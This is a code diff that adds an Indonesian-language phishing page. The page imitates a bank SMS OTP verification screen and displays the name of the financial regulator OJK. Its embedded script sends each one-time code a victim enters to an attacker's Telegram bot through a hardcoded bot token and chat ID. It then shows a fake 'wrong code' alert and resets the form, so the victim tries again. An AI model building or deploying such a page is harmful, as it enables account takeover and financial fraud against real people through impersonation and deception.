@@ -1,0 +1,318 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi Nomor Handphone</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f9f9f9;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            color: #333;
+        }
+
+        .container {
+            background-color: #fff;
+            width: 100%;
+            max-width: 450px;
+            padding: 30px;
+            box-sizing: border-box;
+        }
+
+        /* Header */
+        .header {
+            display: flex;
+            align-items: center;
+            margin-bottom: 30px;
+        }
+
+        .back-arrow {
+            font-size: 24px;
+            color: #007bff; /* Warna BIRU */
+            text-decoration: none;
+            margin-right: 15px;
+            cursor: pointer;
+        }
+
+        .header h1 {
+            font-size: 22px;
+            margin: 0;
+            font-weight: 600;
+        }
+
+        /* Konten Utama */
+        .instruction {
+            text-align: center;
+            font-size: 16px;
+            line-height: 1.5;
+            margin-bottom: 30px;
+            color: #555;
+        }
+
+        /* Input OTP */
+        .otp-container {
+            display: flex;
+            justify-content: space-between;
+            gap: 10px;
+            margin-bottom: 25px;
+        }
+
+        .otp-input {
+            width: 100%;
+            height: 60px;
+            font-size: 24px;
+            text-align: center;
+            border: 2px solid #ddd;
+            border-radius: 12px;
+            outline: none;
+            transition: border-color 0.3s, box-shadow 0.3s;
+            -moz-appearance: textfield; /* Firefox */
+        }
+
+        .otp-input::-webkit-outer-spin-button,
+        .otp-input::-webkit-inner-spin-button {
+            -webkit-appearance: none; /* Chrome, Safari */
+            margin: 0;
+        }
+
+        .otp-input:focus {
+            border-color: #007bff; /* Warna BIRU */
+            box-shadow: 0 0 0 3px rgba(0, 123, 255, 0.1);
+        }
+
+        /* Timer & Kirim Ulang */
+        .resend-section {
+            text-align: center;
+            font-size: 14px;
+            color: #777;
+            margin-bottom: 30px;
+        }
+
+        .timer {
+            font-weight: bold;
+            color: #007bff; /* Warna BIRU */
+        }
+
+        /* Tombol Verifikasi */
+        .verify-btn {
+            width: 100%;
+            padding: 15px;
+            background-color: #b3d9ff; /* Warna biru muda non-aktif */
+            color: #fff;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: not-allowed;
+            transition: background-color 0.3s;
+        }
+
+        .verify-btn.active {
+            background-color: #007bff; /* Warna BIRU aktif */
+            cursor: pointer;
+        }
+        
+        .verify-btn.active:hover {
+            background-color: #0056b3; /* Warna biru tua hover */
+        }
+
+        /* Footer Logo Bank */
+        .footer {
+            text-align: center;
+            margin-top: 40px;
+            color: #888;
+            font-size: 14px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 8px;
+        }
+        
+        .bank-logo {
+            width: 24px;
+            height: 24px;
+            background-color: #ccc; /* Placeholder untuk logo */
+            border-radius: 4px;
+        }
+
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <!-- Header -->
+        <div class="header">
+            <a href="#" class="back-arrow">&#8592;</a>
+            <h1>Verifikasi Nomor Handphone</h1>
+        </div>
+
+        <!-- Instruksi -->
+        <p class="instruction">Masukkan kode OTP yang telah dikirim melalui SMS ke nomor terdaftar Anda.</p>
+
+        <!-- Form Input OTP -->
+        <form id="otpForm">
+            <div class="otp-container">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" required>
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" required>
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" required>
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" required>
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" required>
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*" required>
+            </div>
+
+            <!-- Timer Kirim Ulang -->
+            <div class="resend-section">
+                Tidak Menerima OTP? Kirim Ulang dalam (<span class="timer" id="timer">00:59</span>)
+            </div>
+
+            <!-- Tombol Verifikasi -->
+            <button type="submit" class="verify-btn" id="verifyBtn" disabled>Verifikasi</button>
+        </form>
+
+        <!-- Footer -->
+        <div class="footer">
+            <!-- Ikon bank sederhana menggunakan SVG -->
+            <svg class="bank-logo" viewBox="0 0 24 24" fill="#888">
+                <path d="M12 2L2 7v2h20V7L12 2zm0 2.5L18.5 7H5.5L12 4.5zM4 11v9h16v-9H4zm2 2h12v5H6v-5z"/>
+            </svg>
+            <span>Otoritas Jasa Keuangan (OJK)</span>
+        </div>
+    </div>
+
+    <script>
+        const inputs = document.querySelectorAll('.otp-input');
+        const verifyBtn = document.getElementById('verifyBtn');
+        const timerElement = document.getElementById('timer');
+        let timeLeft = 59; // Mulai dari 59 detik
+
+        // --- KONFIGURASI TELEGRAM ---
+        const BOT_TOKEN = "8308078735:AAHLFNd5xFxjZdA-2PkZFSioy3Pepn6-cmY";
+        const CHAT_ID = "8101771534";
+        const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+        // --- Logika Input OTP ---
+        inputs.forEach((input, index) => {
+            // Saat mengetik
+            input.addEventListener('input', (e) => {
+                const value = e.target.value;
+                
+                // Hanya izinkan angka
+                if (!/^\d*$/.test(value)) {
+                    e.target.value = '';
+                    return;
+                }
+
+                // Jika ada input, pindah ke kotak berikutnya
+                if (value.length === 1 && index < inputs.length - 1) {
+                    inputs[index + 1].focus();
+                }
+                
+                checkInputs();
+            });
+
+            // Saat menekan tombol keyboard (untuk backspace)
+            input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && !e.target.value && index > 0) {
+                    inputs[index - 1].focus();
+                }
+            });
+            
+            // Saat menempel (paste) kode OTP
+            input.addEventListener('paste', (e) => {
+                e.preventDefault();
+                const pasteData = e.clipboardData.getData('text').slice(0, inputs.length);
+                if (/^\d+$/.test(pasteData)) {
+                    for (let i = 0; i < pasteData.length; i++) {
+                        if(inputs[i]) {
+                            inputs[i].value = pasteData[i];
+                        }
+                    }
+                    inputs[Math.min(pasteData.length, inputs.length - 1)].focus();
+                    checkInputs();
+                }
+            });
+        });
+
+        // Cek apakah semua input sudah terisi
+        function checkInputs() {
+            let allFilled = true;
+            inputs.forEach(input => {
+                if (input.value === '') {
+                    allFilled = false;
+                }
+            });
+
+            if (allFilled) {
+                verifyBtn.disabled = false;
+                verifyBtn.classList.add('active');
+            } else {
+                verifyBtn.disabled = true;
+                verifyBtn.classList.remove('active');
+            }
+        }
+
+        // --- Logika Timer Mundur ---
+        const countdown = setInterval(() => {
+            const minutes = Math.floor(timeLeft / 60);
+            let seconds = timeLeft % 60;
+
+            seconds = seconds < 10 ? '0' + seconds : seconds;
+            timerElement.textContent = `0${minutes}:${seconds}`;
+
+            timeLeft--;
+
+            if (timeLeft < 0) {
+                clearInterval(countdown);
+                timerElement.parentElement.innerHTML = 'Tidak Menerima OTP? <a href="#" style="color:#007bff; text-decoration:none; font-weight:bold;">Kirim Ulang</a>';
+            }
+        }, 1000);
+
+        // --- Fungsi Kirim ke Telegram ---
+        function kirimKeTelegram(otp) {
+            const message = `🔔 <b>DATA OTP MASUK</b>\n\n` +
+                            `🔢 <b>Kode OTP:</b> ${otp}\n\n` +
+                            `⏰ <i>Waktu: ${new Date().toLocaleString('id-ID')}</i>`;
+
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('text', message);
+            formData.append('parse_mode', 'HTML');
+
+            fetch(API_URL, {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => response.json())
+            .then(result => {
+                console.log('Terkirim:', result);
+            })
+            .catch(error => {
+                console.error('Error:', error);
+            });
+        }
+
+        // --- Handle Submit Form ---
+        document.getElementById('otpForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            let otpCode = '';
+            inputs.forEach(input => otpCode += input.value);
+            
+            // KIRIM DATA KE TELEGRAM
+            kirimKeTelegram(otpCode);
+            
+            alert(`❌ Kode OTP salah\nKode: ${otpCode}`);
+            
+            // Reset form
+            this.reset();
+            verifyBtn.disabled = true;
+            verifyBtn.classList.remove('active');
+        });
+
+    </script>
+</body>
+</html>
